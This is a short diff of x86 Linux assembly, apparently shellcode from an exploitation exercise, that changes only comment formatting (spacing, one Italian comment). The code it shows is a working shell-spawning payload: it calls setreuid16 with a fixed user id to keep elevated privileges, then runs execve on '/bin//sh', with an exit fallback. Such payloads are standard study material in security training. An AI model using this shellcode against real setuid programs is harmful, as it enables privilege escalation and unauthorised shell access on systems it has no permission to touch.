@@ -208,7 +208,7 @@ _start:
     mov cx, 0x3a9f       ;-> euid
     int    0x80
 
-    ; setreuid16(15007, 15007)
+    ;setreuid16(15007, 15007)
 
     xor eax, eax
 
@@ -217,21 +217,21 @@ _start:
     push 0x6e69622f
     mov ebx, esp
 
-    ; argv = {"/bin//sh", NULL}
+    ;argv = {"/bin//sh", NULL}
     push eax             ;argv[1] = NULL
     push ebx             ;argv[0] = &"/bin//sh"
     mov ecx, esp         ;ecx = argv
 
-    ; envp = {NULL}
+    ;envp = {NULL}
     xor edx, edx
     push edx
     mov edx, esp         ;edx = envp
 
-    ; execve("/bin//sh", argv, envp)
+    ;execve("/bin//sh", argv, envp)
     mov al, 0x0b
     int 0x80
 
-    ; Se execve fallisce, termina il processo
+    ;se execve fallisce, termina il processo
     mov ebx, eax
     xor eax, eax
     inc eax
